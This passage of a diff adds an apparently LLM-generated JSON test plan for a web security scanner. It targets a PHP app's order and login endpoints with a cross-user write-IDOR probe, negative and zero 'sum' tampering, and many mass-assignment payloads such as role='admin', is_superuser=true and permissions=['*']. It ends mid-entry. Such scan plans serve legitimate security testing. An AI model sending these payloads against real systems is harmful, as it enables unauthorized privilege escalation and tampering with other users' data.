@@ -1,0 +1,1541 @@
+[
+  {
+    "id": "write-idor-1",
+    "vuln_class": "write_idor",
+    "description": "Cross-user write: attacker modifies victim's object at POST /index.php/Home/Index/updateUserSettingName. Endpoint updates a user setting (name) addressed by a user identifier in the body. If the server derives the target user from a tamperable id field (e.g. userId/uid) rather than the authenticated session, an attacker can modify another user's setting, making this a write-IDOR candidate.",
+    "steps": [],
+    "mutation": {
+      "type": "cross_user_object_write",
+      "endpoint": "POST /index.php/Home/Index/updateUserSettingName",
+      "method": "POST",
+      "path": "/index.php/Home/Index/updateUserSettingName",
+      "id_source": "victim",
+      "run_as": "attacker",
+      "owner": "victim",
+      "object_id": null,
+      "write_field": "value",
+      "id_in": "body",
+      "id_field": "uid",
+      "body_template": {
+        "uid": 0,
+        "type": 1,
+        "value": "fz-victim"
+      },
+      "body_format": "form",
+      "read_path": "/index.php/Home/Index/login?phone=13800000002&password=Passw0rd123",
+      "read_field": "userName"
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "logic-1",
+    "vuln_class": "logic_param",
+    "description": "Set 'sum' to 0 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "sum",
+      "value": 0,
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "sum",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "logic-2",
+    "vuln_class": "logic_param",
+    "description": "Set 'sum' to -1 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "sum",
+      "value": -1,
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "sum",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "logic-3",
+    "vuln_class": "logic_param",
+    "description": "Set 'sum' to 0.01 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "sum",
+      "value": 0.01,
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "sum",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "logic-4",
+    "vuln_class": "logic_param",
+    "description": "Set 'sum' to -9999999.99 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "sum",
+      "value": -9999999.99,
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "sum",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "logic-5",
+    "vuln_class": "logic_param",
+    "description": "Set 'sum' to 1e-08 and complete the order; expect the invariant to hold but it may not.",
+    "steps": [],
+    "mutation": {
+      "type": "invariant_violation",
+      "field": "sum",
+      "value": 1e-08,
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "invariant": {
+        "field": "sum",
+        "op": ">=",
+        "value": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-1",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited role='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "role": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-2",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited role_id=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "role_id",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "role_id": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role_id",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-3",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited roles=['admin'].",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "roles",
+        "value": [
+          "admin"
+        ]
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "roles": [
+              "admin"
+            ]
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "roles",
+        "equals": [
+          "admin"
+        ]
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-4",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited is_admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "is_admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-5",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited isAdmin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "isAdmin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "isAdmin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "isAdmin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-6",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-7",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited is_superuser=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_superuser",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "is_superuser": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_superuser",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-8",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited superuser=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "superuser",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "superuser": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "superuser",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-9",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited is_staff=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_staff",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "is_staff": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_staff",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-10",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited permissions=['*'].",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "permissions",
+        "value": [
+          "*"
+        ]
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "permissions": [
+              "*"
+            ]
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "permissions",
+        "equals": [
+          "*"
+        ]
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-11",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited permission_level=99.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "permission_level",
+        "value": 99
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "permission_level": 99
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "permission_level",
+        "equals": 99
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-12",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited privilege='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "privilege",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "privilege": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "privilege",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-13",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited access_level='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "access_level",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "access_level": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "access_level",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-14",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited scope='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "scope",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "scope": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "scope",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-15",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/uploadOrder with unsolicited group='administrators'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/uploadOrder",
+      "method": "POST",
+      "injected_field": {
+        "name": "group",
+        "value": "administrators"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "body": {
+            "pid": "x",
+            "uid": "x",
+            "sum": "x",
+            "group": "administrators"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "group",
+        "equals": "administrators"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-16",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited role='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "role": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-17",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited role_id=1.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "role_id",
+        "value": 1
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "role_id": 1
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "role_id",
+        "equals": 1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-18",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited roles=['admin'].",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "roles",
+        "value": [
+          "admin"
+        ]
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "roles": [
+              "admin"
+            ]
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "roles",
+        "equals": [
+          "admin"
+        ]
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-19",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited is_admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "is_admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-20",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited isAdmin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "isAdmin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "isAdmin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "isAdmin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-21",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited admin=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "admin",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "admin": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "admin",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-22",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited is_superuser=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_superuser",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "is_superuser": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_superuser",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-23",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited superuser=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "superuser",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "superuser": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "superuser",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-24",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited is_staff=True.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "is_staff",
+        "value": true
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "is_staff": true
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "is_staff",
+        "equals": true
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-25",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited permissions=['*'].",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "permissions",
+        "value": [
+          "*"
+        ]
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "permissions": [
+              "*"
+            ]
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "permissions",
+        "equals": [
+          "*"
+        ]
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-26",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited permission_level=99.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "permission_level",
+        "value": 99
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "permission_level": 99
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "permission_level",
+        "equals": 99
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-27",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited privilege='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "privilege",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "privilege": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "privilege",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-28",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited access_level='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "access_level",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "access_level": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "access_level",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-29",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited scope='admin'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "scope",
+        "value": "admin"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "scope": "admin"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "scope",
+        "equals": "admin"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "massassign-30",
+    "vuln_class": "mass_assignment",
+    "description": "Create object at /index.php/Home/Index/login with unsolicited group='administrators'.",
+    "steps": [],
+    "mutation": {
+      "type": "mass_assignment",
+      "path": "/index.php/Home/Index/login",
+      "method": "POST",
+      "injected_field": {
+        "name": "group",
+        "value": "administrators"
+      },
+      "plan": [
+        {
+          "method": "POST",
+          "path": "/index.php/Home/Index/login",
+          "body": {
+            "email": "x",
+            "group": "administrators"
+          },
+          "identity": "attacker",
+          "observe": true
+        }
+      ],
+      "privilege_check": {
+        "field": "group",
+        "equals": "administrators"
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-1",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'sum'=0; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": 0
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-2",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'sum'=-1; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": -1
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-3",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'sum'=1000000; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": 1000000
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-4",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'sum'=0.01; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": 0.01
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-5",
+    "vuln_class": "flow_logic",
